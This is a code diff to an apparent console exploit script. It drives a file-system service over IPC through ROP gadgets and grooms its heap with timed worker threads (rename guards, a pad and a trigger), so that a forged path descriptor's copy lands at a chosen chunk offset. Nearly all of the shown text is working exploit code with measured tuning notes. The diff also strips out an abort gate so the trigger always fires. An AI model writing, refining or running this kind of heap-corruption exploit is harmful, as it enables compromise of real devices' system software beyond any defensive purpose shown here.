@@ -31,14 +31,14 @@
  * must carve a fresh class-42 page inside the window, because an aim of 0x340 needs the
  * trigger's scratch to be the fifth chunk of the page the guards filled. A `dip=0xCC0` means
  * the guards were served by an older slab, so the scratch sits far from the array and the run
- * is a measured miss. The band is a note on this build: `judgeAccounting` keeps `inside =
- * true`, so the shot always leaves. A miss at 0x340 is a short write, which is safe; a cross
- * is impossible by construction (llm/SOLVER-GUIDELINES.md, ALLOC-19).
+ * is a measured miss. The dose is a note, never a veto: the readback is the verdict, and a miss
+ * at 0x340 is a short write, which is safe. A cross is impossible by construction
+ * (llm/SOLVER-GUIDELINES.md, ALLOC-19).
  *
- * The trigger worker reads the counter twice and parks on its gate; the payload reads those
- * replies, computes the band, and blanks the path (`write8(triggerSource, 0)`) if
- * `decision.abort` is ever set. An empty path is refused before any allocation, so restoring
- * the gate to authority cannot cost a run.
+ * The trigger fires on its own clock -- the group release, its delay, then the copy -- and the
+ * counter reads follow the shot. Reading before it put a payload round trip inside the window,
+ * and once the wave's parked requests saturate the service's handler pool that round trip
+ * costs milliseconds and lets the guards finish before the copy allocates.
  *
  * Usage: npm run send -- --entry examples/probe-solver.mjs <console-ip>
  *        npm run example:probe-solver:logs -- <console-ip>
@@ -677,13 +677,36 @@ const RENAME_CMD = 5;
  * the full 0xCC0, three runs out of three. Ordering is not what the dose needs; simultaneous
  * arrival is.
  */
+/*
+ * Every role runs at the borrowed base priority. Spreading nine roles over nine levels starved
+ * all of them: launched at base+0..base+8, not one reached its send and the wave never ran
+ * (2026-12-07). The base is the only level proven on this console, and the order inside it is
+ * the launch order, which is the order the roles are pushed below.
+ *
+ * The trigger's position no longer depends on being above the guards: it is launched last but
+ * its delay is short enough to leave before the first rename returns, which is what parked=4/4
+ * measures.
+ */
 const WAVE_ORDERED_PRIORITIES = false;
 const WAVE_PRIORITY_STEP = WAVE_ORDERED_PRIORITIES ? 1 : 0;
+const TRIGGER_PRIORITY = 0;
+const GUARD_PRIORITY_BASE = 0;
 /*
- * Two renames, spread by 50 us so both requests are inside fsp-srv at the same time: four
- * chunks live, which is the shape the reference uses and the one the 0x1c0 doses came from.
+ * Four renames, released together. Two take exactly the five chunks still free in the class-42
+ * slab the wave inherits, so the next two carve a fresh slab: two chunks each fill its first
+ * four, and the trigger's copy is the fifth. Eight path chunks live at once is also the shape
+ * production reads, `dose=4/4(8ch)`.
+ *
+ * No delays: a sleep inside a pinned worker does not wake in order of its value (measured
+ * 2026-12-07: the guards at 0 and 100 us were still in the service while those at 50 and 150 had
+ * returned), so simultaneous release is the only way to have all four in flight at once.
+ *
+ * The first two clone at arm time, the last two when the wave launches: four extra domain
+ * objects held across the construction pushed step 6's six opens past the domain table and
+ * killed the payload right after 6a.
  */
-const GUARD_DELAYS_NS = [0n, 50000n];
+const GUARD_DELAYS_NS = [0n, 0n, 0n, 0n];
+const GUARDS_CLONED_EARLY = 2;
 const WAVE_GUARDS = GUARD_DELAYS_NS.length;
 /* Snapshots of the two completion bytes while the handlers come in. */
 /*
@@ -693,7 +716,11 @@ const WAVE_GUARDS = GUARD_DELAYS_NS.length;
  * 80 us was too early: the trigger's own counter reads then landed before the guards had
  * allocated. This is the knob to sweep if the trigger's own charge reads zero.
  */
-const WAVE_TRIGGER_DELAY_NS = 200000n;
+/*
+ * The trigger fires on a fact, not on a clock: it waits for the flag each guard raises just
+ * before its send, so its copy leaves within microseconds of the fourth one rather than after a
+ * delay nobody can tune. Production gates its trigger the same way.
+ */
 /*
  * The commit, which the fork and the production both run: its dirty blocks make the save-wide
  * mutex held for milliseconds, so the two guard handlers park with their buffers allocated
@@ -736,10 +763,12 @@ const DONE_COMMIT = 0x538;
 /*
  * The lead between the commit going in flight and the guards being released. It has to sit
  * inside the commit's window, and ours is short: measured with the guards' state as the
- * witness, a 2 ms lead lands after the commit has already returned, and the guards serialise.
- * 200 us is the value the guard-dose probe settled on for this console.
+ * witness, a 2 ms lead lands after the commit has already returned, and the guards serialise
+ * (re-confirmed 2026-12-07: parked=1/4 with the 2 ms constant, log 20261207-194459-917Z).
+ * 200 us is the value the guard-dose probe settled on for this console, and the constant now
+ * carries it.
  */
-const RELEASE_LEAD_NS = 2000000n;
+const RELEASE_LEAD_NS = 200000n;
 /*
  * The fork's trigger path, read from `fieldPayload` in its `stage2-cache-channel.cjs`: the
  * buffer is `aim + tail + 1` bytes, the `..\` prefix sits at 0, and the forged descriptor
@@ -781,7 +810,7 @@ const GATE_GROUP_RELEASED = 0x400;
 const DONE_GUARD_BASE = 0x500;
 const DONE_TRIGGER = 0x528;
 const START_TRIGGER = 0x550;
-const ACCOUNTING_DONE = 0x558;
+
 /*
  * The commit's frame steps. Two ticks bracket the send, and the frame stores every step's
  * return value, so the commit is timed from the inside instead of from the payload's polling
@@ -797,9 +826,33 @@ const LOAD_TICK_AFTER = COMMIT_TICK_AFTER;
 const CHARGE_TICK_BEFORE = COMMIT_TICK_BEFORE;
 const CHARGE_SEND_STEP = COMMIT_SEND_STEP;
 const CHARGE_TICK_AFTER = COMMIT_TICK_AFTER;
-const FIRE_GATE = 0x560;
+
 /* Set right before a guard's send, so "not finished" and "not started" stay distinct. */
-const START_GUARD_BASE = 0x540;
+const START_GUARD_BASE = 0x590;
+/* Raised by each guard just before its send, so the payload can see all four in flight. */
+const GATE_GUARD_LAUNCHED_BASE = 0x5c0;
+/*
+ * The payload raises this once those four bytes read 1, and the trigger waits on it. The trigger
+ * cannot wait on the guard bytes themselves: F_WaitForAddress is an event wait, it returns when
+ * the address changes, not when it already holds the value. The trigger starts after the guards,
+ * so by then all four are set and it would block until its 5 s timeout (measured 2026-12-07).
+ */
+const FIRE_GATE = 0x5e0;
+/* Poll step and bound for the four launch bytes: 20 us, so the copy leaves that soon after. */
+const FIRE_POLL_NS = 20000n;
+const FIRE_POLL_SLICES = 100;
+/*
+ * The pad: one CreateFile, a write, so it parks behind the charge like a rename but takes a
+ * single path chunk. Four renames hold eight, which is the five chunks of the inherited slab
+ * plus three of a fresh page: the trigger then takes that page's fourth chunk and misses
+ * (measured 2026-12-07, post=0x1cf0). The pad's ninth chunk leaves the page's fifth for the
+ * trigger, which is d = 0x340.
+ */
+const GATE_PAD_RELEASE = 0x600;
+const START_PAD = 0x608;
+const DONE_PAD = 0x610;
+const PAD_SEND_STEP = 2;
+const PAD_LEAD_NS = 50000n;
 const WAVE_SETTLE_NS = 2000000n;
 /*
  * The reference's releaseSettleDelayNs, in milliseconds, spent by yielding to the game loop
@@ -955,28 +1008,6 @@ function buildCommitPacket(packet) {
 }
 
 /*
- * ipcOpenFile returns the moved handle, or zero when the reply refuses, so a refused open is
- * silent. The wave needs the result word when its six fills fail: it is the only thing that
- * separates a missing file from a file this session already holds open.
- */
-function openFileChecked(fsHandle, path, mode, packet, pathBuf) {
-    writeStr(pathBuf, path);
-    prepPacket(packet, (4 | (1 << 16)) >>> 0, 9, []);
-    writeXDesc(packet, 8, pathBuf, path.length + 1);
-    write32(packet + 0x10n, CMIF_MAGIC);
-    write32(packet + 0x18n, 8n);
-    write32(packet + 0x20n, BigInt(mode));
-    sendIPC(fsHandle, packet);
-
-    const reply = cmifReply(packet);
-
-    return {
-        handle: reply.result === 0 && reply.moves.length ? reply.moves[0] : 0,
-        result: Number(reply.result) >>> 0
-    };
-}
-
-/*
  * Build a worker frame once. `sendIndexes` lists the steps that carry a session handle, so
  * the handle slots are known before the frame is launched: a sent worker mutates its own
  * frame, and the pristine copy is what a second launch restores from.
@@ -1051,7 +1082,7 @@ function preparePlacementWave(readerSession) {
     }
 
     /* Same bound as the production wave: every role needs a priority above 63 to sit on. */
-    const lastPriority = scheduling.priority + (WAVE_GUARDS + 1) * WAVE_PRIORITY_STEP;
+    const lastPriority = scheduling.priority + WAVE_PRIORITY_STEP;
 
     if (lastPriority > 63) {
         return failure("priority", "base=" + scheduling.priority + "; need=" + lastPriority);
@@ -1064,7 +1095,9 @@ function preparePlacementWave(readerSession) {
     const guards = [];
 
     for (let index = 0; index < WAVE_GUARDS; index++) {
-        const handle = cloneObject(mount.handle, mount.objId);
+        /* One stands in for a handle the wave clones just before it launches the guard. */
+        const handle = index < GUARDS_CLONED_EARLY
+            ? cloneObject(mount.handle, mount.objId) : 1;
         const source = allocPage(PATH_BYTES + 0x100);
         const destination = allocPage(PATH_BYTES + 0x100);
         const packet = allocPage(0x2000);
@@ -1089,9 +1122,10 @@ function preparePlacementWave(readerSession) {
             waveWait(signal + BigInt(GATE_GROUP_RELEASED)),
             waveSleep(GUARD_DELAYS_NS[index]),
             waveMarkDone(started),
+            waveMarkDone(signal + BigInt(GATE_GUARD_LAUNCHED_BASE + index * 8)),
             waveSend(packet),
             waveMarkDone(done)
-        ], [3], waveScheduling(scheduling, index));
+        ], [4], waveScheduling(scheduling, GUARD_PRIORITY_BASE + index));
 
         guards.push({index, handle, source, destination, packet, started, done, worker});
     }
@@ -1196,6 +1230,40 @@ function preparePlacementWave(readerSession) {
         return failure("dirty", "the commit file could not be created (" + hex(created) + ")");
     }
 
+    /*
+     * The pad's packet, in the shape ipcCreateFile builds, with the CMIF context a raw worker
+     * needs. The file it creates goes away with the wave directory.
+     */
+    let pad = null;
+    let padPacket = 0;
+    let padSource = 0;
+
+    if (RUN_COMMIT) {
+        padSource = allocPage(PATH_BYTES + 0x100);
+        padPacket = allocPage(0x2000);
+
+        if (padSource && padPacket) {
+            const padPath = normalizedPath(WAVE_DIR + "/pad", PATH_CHARS);
+
+            writeStr(padSource, padPath);
+            prepPacket(padPacket, (4 | (1 << 16)) >>> 0, 0x0c, []);
+            writeXDesc(padPacket, 8, padSource, padPath.length + 1);
+            write32(padPacket + 0x10n, CMIF_MAGIC);
+            write32(padPacket + 0x18n, 0n);
+            write32(padPacket + 0x20n, 0n);
+            write32(padPacket + 0x24n, 0n);
+            write64(padPacket + 0x28n, 0x10n);
+            applyCmifContext(padPacket, 9);
+
+            pad = makeWaveWorker([
+                waveWait(signal + BigInt(GATE_PAD_RELEASE)),
+                waveMarkDone(signal + BigInt(START_PAD)),
+                waveSend(padPacket),
+                waveMarkDone(signal + BigInt(DONE_PAD))
+            ], [PAD_SEND_STEP], waveScheduling(scheduling, 0));
+        }
+    }
+
     if (RUN_COMMIT) {
         buildCommitPacket(commitPacket);
 
@@ -1290,21 +1358,20 @@ function preparePlacementWave(readerSession) {
     buildTriggerPacket(triggerPacket, triggerSource, TRIGGER_PATH_BYTES - 1);
 
     /*
-     * The fork's gate lives in this worker, not in the payload: two counter reads then the
-     * shot, all on one thread, so no payload round trip sits between the verdict and the send.
-     * The fork accepts three values, the four guard chunks plus the two transients the
-     * accounting request leaves behind. The verdict stays in the payload, where the band is
-     * computed: it blanks the trigger path before releasing the gate, and an empty path is
-     * refused by the kernel before it allocates, so an aborted shot costs one IPC.
+     * The shot comes first and the counter reads follow it. Reading before the shot put a full
+     * payload round trip inside the window: once parked requests saturate the service's
+     * handler pool, cmd 1009 waits for a free thread and the reads took 3.6 ms instead of 0.4,
+     * which left the guards finished before the trigger allocated. Nothing needs those numbers
+     * to decide anything: the readback is the verdict.
      */
-    const accounting = [allocPage(0x2000), allocPage(0x2000), allocPage(0x2000)];
+    const accounting = [allocPage(0x2000), allocPage(0x2000)];
 
     accounting.forEach(buffer => buildCounterPacket(buffer));
 
     /*
-     * The gate compares the reply's free counter, so its offset inside the packet has to be
-     * known before the frame is built. One extra request in the ordinary phase measures it,
-     * and it is the same layout for every accounting packet afterwards.
+     * One extra request in the ordinary phase records where the free counter sits in the reply.
+     * Nothing gates on it any more, and the sample stays because the ordinary phase has been
+     * measured to the byte with it in place.
      */
     const layoutPacket = allocPage(0x2000);
 
@@ -1315,30 +1382,31 @@ function preparePlacementWave(readerSession) {
 
     const triggerSteps = [
         waveWait(signal + BigInt(GATE_GROUP_RELEASED)),
-        waveSleep(WAVE_TRIGGER_DELAY_NS),
-        waveMarkDone(signal + BigInt(START_TRIGGER)),
-        waveSend(accounting[0]),
-        waveSend(accounting[1])
+        waveWait(signal + BigInt(FIRE_GATE)),
+        waveMarkDone(signal + BigInt(START_TRIGGER))
     ];
 
+    triggerSteps.push(...buildTriggerWrites(triggerPacket, triggerSource));
 
-    if (freeOffset > 0) {
-        /*
-         * The payload reads the two replies, so the worker parks on its verdict gate. The
-         * payload polls in 200 us slices and the commit holds the save mutex for about 3 ms,
-         * so the wait costs one slice and the guards stay parked throughout.
-         */
-        triggerSteps.push(waveMarkDone(signal + BigInt(ACCOUNTING_DONE)));
-        triggerSteps.push(waveWait(signal + BigInt(FIRE_GATE)));
+    /*
+     * The guard completion bytes, copied the instant the copy has left: a byte still zero there
+     * means that rename was still in the service when the trigger allocated, so its two path
+     * chunks were live. The counter alone cannot say how many holders were real.
+     */
+    const parkedBuf = triggerSource + BigInt(TRIGGER_PATH_BYTES + 0x40);
+
+    for (let index = 0; index < WAVE_GUARDS; index++) {
+        triggerSteps.push({fn: GADGET_MEMCPY,
+            args: [parkedBuf + BigInt(index),
+                signal + BigInt(DONE_GUARD_BASE + index * 8), 1n, 0n]});
     }
 
-    triggerSteps.push(...buildTriggerWrites(triggerPacket, triggerSource));
     /*
-     * One read after the shot: the difference against the previous one is what the trigger
-     * itself allocated, which is the only way to see whether its copy joined a slab or carved
-     * a page.
+     * Two reads after the shot, sampled while the charge still holds the mount: they show the
+     * guards' chunks and whatever the trigger's own copy took.
      */
-    triggerSteps.push(waveSend(accounting[2]));
+    triggerSteps.push(waveSend(accounting[0]));
+    triggerSteps.push(waveSend(accounting[1]));
     triggerSteps.push(waveMarkDone(signal + BigInt(DONE_TRIGGER)));
 
     /*
@@ -1346,28 +1414,26 @@ function preparePlacementWave(readerSession) {
      * send on handle zero and fails at the transport, which is silent in the log: the packet
      * keeps the previous reply. The header install is seven requests, one per zero byte, so a
      * single slot would have written one of them and left the forged header incomplete. The
-     * two accounting reads and the post read use the direct session, the seven header writes
-     * use the save clone.
+     * two accounting reads use the direct session, the seven header writes use the save clone.
      */
     const triggerSends = triggerSteps
         .map((step, index) => (step.fn === IPC_SEND_DISPATCHER ? index : -1))
         .filter(index => index >= 0);
     const triggerHandles = triggerSends.map(() => triggerHandle);
 
-    if (freeOffset > 0) {
-        triggerHandles[0] = readerSession;
-        triggerHandles[1] = readerSession;
-        triggerHandles[triggerHandles.length - 1] = readerSession;
-    }
+    /* The last two sends are the counter reads, and they go on the direct session. */
+    triggerHandles[triggerHandles.length - 2] = readerSession;
+    triggerHandles[triggerHandles.length - 1] = readerSession;
 
     const trigger = makeWaveWorker(triggerSteps, triggerSends,
-                                   waveScheduling(scheduling, WAVE_GUARDS));
+                                   waveScheduling(scheduling, TRIGGER_PRIORITY));
 
     return {ok: true, signal, guards, commit, commitHandle, commitPacket, mountObjId: mount.objId,
-        load, loadPacket, charge, chargePacket, chargeFile,
+        load, loadPacket, charge, chargePacket, chargeFile, pad, padPacket,
+        mountHandle: mount.handle,
         trigger, triggerHandle, triggerPacket, accounting, dirtyWrites: 0,
         candidate, scheduling, triggerSource,
-        triggerHandles, commitSource, waveFillPaths, armCommit, armCommitMs,
+        triggerHandles, commitSource, waveFillPaths, armCommit, armCommitMs, parkedBuf,
         fillPacket: allocPage(0x2000), fillPath: allocPage(0x1000),
         readbackHandles: [candidate],
         gate: freeOffset > 0, freeOffset,
@@ -1410,31 +1476,6 @@ function waitForWaveGate(address) {
  * transient moves between the two reads. The band stops well short of a three-chunk dose
  * (0x990) and of a page carve, so a wrong window still rejects.
  */
-function judgeAccounting(prepared, base) {
-    /* Only the samples taken before the shot: the third packet is still a request here. */
-    const replies = prepared.accounting.slice(0, WAVE_GUARDS)
-        .map(buffer => parseCounterReply(buffer));
-    const charges = replies.map(reply => base.free - reply.free);
-
-    /*
-     * The strongest sample decides. The guard renames free their scratch as they return, so a
-     * later read can be smaller than an earlier one by a couple of chunks; the page and the
-     * four chunks are only visible in the sample taken while they are all still live. The
-     * commit's own 32 KiB transient is far above the band, so taking the maximum cannot let
-     * that through.
-     */
-    const charge = Math.max(...charges);
-    /*
-     * The gate no longer decides anything. It sampled a few microseconds from another thread
-     * and read two chunks where four were plausibly in flight, then blanked the path on that
-     * reading and threw the run away. The readback is deterministic and the dose is not, so the
-     * dose becomes a note and the shot always leaves.
-     */
-    const inside = true;
-
-    return {charges, abort: !inside, wouldAbort: !GATE_BANDS.some(band => charge >= band[0] && charge <= band[1])};
-}
-
 /* Whether the trigger reached its send, and whether it came back. */
 function triggerTelemetry(prepared) {
     const started = Number(read8(prepared.signal + BigInt(START_TRIGGER))) & 0xff;
@@ -1527,12 +1568,15 @@ function classifyReadback(before, after) {
 }
 
 /*
- * Empty the class-2 side of the pipeline and see whether a page comes back. The burst test
- * showed that pages return only when their whole slab is empty, and in the pipeline that means
- * closing everything at once: the fine burst, the parking pages, the children and the permanent.
- * Closing is asynchronous, so the counter is read before, right after, and after two yields.
+ * Release P and only P, then run the wave on the hole it leaves. The block is the whole slab
+ * of the page the aim is built on -- the 127 children and the permanent -- so closing it makes
+ * P the one page a bottom-first carve can take. The fine burst and the parking pages stay
+ * open until cleanup: their pages sit below the frontier, and freeing them here would hand the
+ * path class lower pages to carve instead of P. The return is deferred to a page-demanding
+ * allocation, so the counter is read before, after the yields that let the game's own traffic
+ * apply the free, and after the kick.
  */
-async function runPlacementWave({readerSession, packet, arena, block, prepared, fine, parking}) {
+async function runPlacementWave({readerSession, packet, arena, block, prepared}) {
     /*
      * The readback baseline comes first, then a sample that absorbs the read's transient, so
      * `before` is taken on a quiet heap.
@@ -1564,39 +1608,21 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared, 
      * becomes the fifth chunk of a page. With the fill after the kick the run died there, so
      * it keeps the order that already produced the page-plus-four-chunks dose once.
      */
-    let filled = 0;
-    let fillResult = 0;
-
-    for (const path of prepared ? prepared.waveFillPaths : []) {
-        const opened = openFileChecked(prepared.commitHandle, path, 2,
-                                       prepared.fillPacket, prepared.fillPath);
-
-        if (opened.handle) {
-            filled++;
-        } else if (fillResult === 0) {
-            fillResult = opened.result;
-        }
-    }
-
     const beforeRelease = sampleFree(readerSession, packet);
-    let closeFailures = 0;
 
     /*
-     * Everything class-2 goes at once. A page returns only once its whole slab is empty, so
-     * closing the block alone returns nothing -- measured as release=0x0 on every run that did
-     * it, while closing the block, the fine burst and the parking pages together returns about
-     * 0xcd00. The wait below is what lets the free be applied at all: a kernel sleep of 8 ms
-     * returns nothing, yielding to the game for 40 to 60 ms returns everything.
+     * P's slab only, permanent included: the one page the wave is built to frame. The parking
+     * pages and the fine burst are not closed here -- they go back at cleanup -- because their
+     * pages sit below the frontier, and the full close was measured handing the pool about
+     * 0xcb20 (close=0x4c60 kick=0x7fe0, 2026-12-07): thirteen pages, of which any could steal
+     * the carve P needs to take.
+     *
+     * The old "closing the block alone returns nothing" reading was deferred, not absent: a
+     * page comes back on the next page-demanding allocation, and the kick of that era served
+     * its chunk from the class-2 freelist the 6a release had left, so it never asked for a
+     * page. The waits below are what apply the return, through the game's own traffic.
      */
-    closeFailures = closeChildren(arena.session, block, packet);
-
-    if (fine && fine.ok) {
-        closeFailures += closeChildren(arena.session, fine.objects, packet);
-    }
-
-    for (const page of parking || []) {
-        closeFailures += closeChildren(page.session, page.objects, packet);
-    }
+    const closeFailures = closeChildren(arena.session, block, packet);
 
     /*
      * Let the close land. A thread sleep does not do it -- the free is applied when the game's
@@ -1652,22 +1678,52 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared, 
      * remaining workers and never launched or joined them, which is not something the join loop
      * can recover from.
      */
+    /*
+     * The two guards that were not cloned at arm time take their clone here. What those clones
+     * cost is sampled around them: they are the only allocation this probe makes between the
+     * construction and the window, and a carved page here would move the slab the guards are
+     * meant to find.
+     */
+    const beforeClones = sampleFree(readerSession, packet);
+
+    for (const guard of prepared.guards) {
+        if (guard.handle === 1) {
+            guard.handle = cloneObject(prepared.mountHandle, prepared.mountObjId);
+        }
+    }
+
+    const afterClones = sampleFree(readerSession, packet);
+    const cloneCost = beforeClones.ok && afterClones.ok
+        ? afterClones.free - beforeClones.free : 0;
+
+    const waveGuards = prepared.guards.filter(guard => guard.handle !== 0);
+
+    /* Filled by the fire poll below and printed on the gate line after the wave. */
+    let fireLaunched = 0;
+    let fireAttempts = 0;
+
+    const padHandle = prepared.pad
+        ? cloneObject(prepared.mountHandle, prepared.mountObjId) : 0;
+
+    prepared.padHandle = padHandle;
     const launched = [
         prepared.charge ? launchWaveWorker(prepared.charge, prepared.chargeFile) : null,
         prepared.commit ? launchWaveWorker(prepared.commit, prepared.commitHandle) : null,
         prepared.load ? launchWaveWorker(prepared.load, prepared.candidate) : null,
-        ...guards.map(guard => launchWaveWorker(guard.worker, guard.handle)),
+        prepared.pad && padHandle
+            ? launchWaveWorker(prepared.pad, padHandle) : null,
+        ...waveGuards.map(guard => launchWaveWorker(guard.worker, guard.handle)),
         launchWaveWorker(prepared.trigger, prepared.triggerHandles)
     ];
 
-    note("7 wave: fill=" + filled + "/" + (prepared ? prepared.waveFillPaths.length : 0) +
-        (fillResult === 0 ? "" : " refused=0x" + fillResult.toString(16)) +
+    note("7 wave: guards=" + waveGuards.length +
         " after-fill=" + hex(beforeRelease.ok ? beforeRelease.free : 0) +
         " wait=" + hex(releaseControl.ok ? releaseControl.free : 0) +
         " churn=" + signedHex(beforeRelease.ok && releaseControl.ok
         ? releaseControl.free - beforeRelease.free : 0) +
         " base=" + hex(base.free) + " release=" + signedHex(closeBytes) +
-        " kick=" + signedHex(kickBytes) + " launching=" + launched.length);
+        " kick=" + signedHex(kickBytes) + " clones=" + signedHex(cloneCost) +
+        " launching=" + launched.length);
 
     const active = launched.filter(worker => worker !== null);
 
@@ -1708,28 +1764,41 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared, 
      * durations are in the log; if neither reaches the lead, the guards cannot park.
      */
     call_rop(F_Sleep, RELEASE_LEAD_NS);
+
+
     call_rop(F_SignalToAddress, prepared.signal + BigInt(GATE_GROUP_RELEASED), 1n, 0n, 0x7FFFFFFFn);
 
-    let decision = null;
-    let accounted = 0;
+    /*
+     * The pad goes first, one lead before the renames, so its single chunk is taken from the
+     * inherited slab before they ask for theirs.
+     */
+    if (prepared.pad && padHandle) {
+        call_rop(F_SignalToAddress, prepared.signal + BigInt(GATE_PAD_RELEASE), 1n, 0n, 0x7FFFFFFFn);
+        call_rop(F_Sleep, PAD_LEAD_NS);
+    }
 
-    if (prepared.gate) {
-        /*
-         * One payload step inside the window, and it has to be short: read the two replies,
-         * compare against a band, blank the path on abort, release the worker. No logging
-         * here, because a log yields to the game loop and the commit only holds the mutex so
-         * long. A blanked path is an empty string, which the kernel refuses before it
-         * allocates, so an aborted shot never reaches the heap.
-         */
-        accounted = waitForWaveGate(prepared.signal + BigInt(ACCOUNTING_DONE));
-        decision = judgeAccounting(prepared, base);
+    /*
+     * Fire the instant every rename has been handed to the service. The four bytes are payload
+     * memory, so this loop costs the file system nothing; FIRE_POLL_NS bounds how late the copy
+     * can leave after the fourth send.
+     */
+    for (; fireAttempts < FIRE_POLL_SLICES; fireAttempts++) {
+        fireLaunched = 0;
 
-        if (decision.abort) {
-            write8(prepared.triggerSource, 0n);
+        for (let index = 0; index < WAVE_GUARDS; index++) {
+            if (Number(read8(prepared.signal + BigInt(GATE_GUARD_LAUNCHED_BASE + index * 8))) & 0xff) {
+                fireLaunched++;
+            }
         }
 
-        call_rop(F_SignalToAddress, prepared.signal + BigInt(FIRE_GATE), 1n, 0n, 0x7FFFFFFFn);
+        if (fireLaunched === WAVE_GUARDS) {
+            break;
+        }
+
+        call_rop(F_Sleep, FIRE_POLL_NS);
     }
+
+    call_rop(F_SignalToAddress, prepared.signal + BigInt(FIRE_GATE), 1n, 0n, 0x7FFFFFFFn);
 
     const waited = waitForWaveGate(prepared.signal + BigInt(DONE_TRIGGER));
     /*
@@ -1790,23 +1859,29 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared, 
     note("7 packets: " + packets.join(" | "));
 
     /*
-     * The trigger's own cost, as the difference between the read taken right before the shot
-     * and the one taken right after it: an existing slab charges its chunk size, a fresh page
-     * charges a page plus the chunk. That number says which one happened.
+     * Every sample is taken after the shot, so the largest one is the live set the copy landed
+     * in: four guard chunks alone mean the trigger carved its slab, a page and five chunks mean
+     * the shot took the fifth chunk of a fresh one.
      */
-    const postCharge = reported[2];
-    const shotCost = postCharge !== null && reported[1] !== null
-        ? postCharge - reported[1] : null;
-    const pathByte = prepared.gate ? Number(read8(prepared.triggerSource)) & 0xff : -1;
-    const judged = decision ? decision.charges : [];
+    const strongest = reported.filter(charge => charge !== null)
+        .reduce((best, charge) => (best === null || charge > best ? charge : best), null);
+    const pathByte = Number(read8(prepared.triggerSource)) & 0xff;
 
-    note("7 shot: cost=" + (shotCost === null ? "?" : signedHex(shotCost)) +
-        " post=" + (postCharge === null ? "?" : signedHex(postCharge)) +
+    /*
+     * A zero completion byte at the snapshot is a rename that had not returned yet, so its two
+     * chunks were still allocated when the trigger's copy took its own.
+     */
+    const parked = prepared.guards.filter((guard, index) =>
+        (Number(read8(prepared.parkedBuf + BigInt(index))) & 0xff) === 0).length;
+
+    note("7 parked: " + parked + "/" + prepared.guards.length +
+        " bytes=" + prepared.guards.map((guard, index) =>
+        Number(read8(prepared.parkedBuf + BigInt(index))) & 0xff).join(","));
+    note("7 shot: post=" + (strongest === null ? "?" : signedHex(strongest)) +
         " aim=" + hex(TRIGGER_AIM) + " path=" + hex(TRIGGER_PATH_BYTES));
-    note("7 gate: abort=" + (decision ? Number(decision.abort) : "ungated") +
-        " would=" + (decision ? Number(decision.wouldAbort) : "?") +
-        " accounting=" + accounted +
-        " charges=" + judged.map(charge => charge === null ? "?" : signedHex(charge)).join(",") +
+    note("7 gate: fire=" + fireLaunched + "/" + WAVE_GUARDS + "@" + fireAttempts +
+        " charges=" + reported.map(charge =>
+        charge === null ? "?" : signedHex(charge)).join(",") +
         " path=" + (pathByte === 0 ? "blanked" : hex(pathByte)) +
         " band=" + GATE_BANDS.map(band =>
         signedHex(band[0]) + ".." + signedHex(band[1])).join("|"));
@@ -1828,6 +1903,12 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared, 
             " send=0x" + (Number(readFrameResult(prepared.commit.frame, COMMIT_SEND_STEP)) >>> 0).toString(16) +
             " hold=" + frameHold(prepared.commit, COMMIT_TICK_BEFORE, COMMIT_TICK_AFTER) +
             " armMs=" + prepared.armCommitMs);
+    }
+
+    if (prepared.pad && padHandle) {
+        note("7 pad: reply=" + describeWaveReply(prepared.padPacket) +
+            " started=" + (Number(read8(prepared.signal + BigInt(START_PAD))) & 0xff) +
+            " done=" + (Number(read8(prepared.signal + BigInt(DONE_PAD))) & 0xff));
     }
 
     if (prepared.charge) {
@@ -2338,7 +2419,7 @@ async function runGroomingPipeline(readerSession, packet) {
     /*
      * 5d and 7. The page's own proof and the wave. Closing the 128 chunks returns nothing by
      * itself, because the slab keeps its pages; the block comes back on the next allocation.
-     * The wave does the release in band, lets the kick return the page, then starts the two
+     * The wave does the release in band, lets the kick return the page, then starts the guard
      * renames on the hole that leaves. The log line carries both readings.
      */
     const pageBlock = children.objects.slice();
@@ -2354,7 +2435,7 @@ async function runGroomingPipeline(readerSession, packet) {
     }
 
     const fired = await runPlacementWave({readerSession, packet, arena, block: pageBlock,
-        prepared: wave, fine, parking});
+        prepared: wave});
 
     last = fired.last;
 
@@ -2380,6 +2461,12 @@ async function runGroomingPipeline(readerSession, packet) {
 
     if (wave) {
         wave.guards.forEach(guard => closeHandle(guard.handle));
+
+        if (wave.padHandle) {
+            closeHandle(wave.padHandle);
+            wave.padHandle = 0;
+        }
+
         closeHandle(wave.triggerHandle);
         closeHandle(wave.candidate);
 
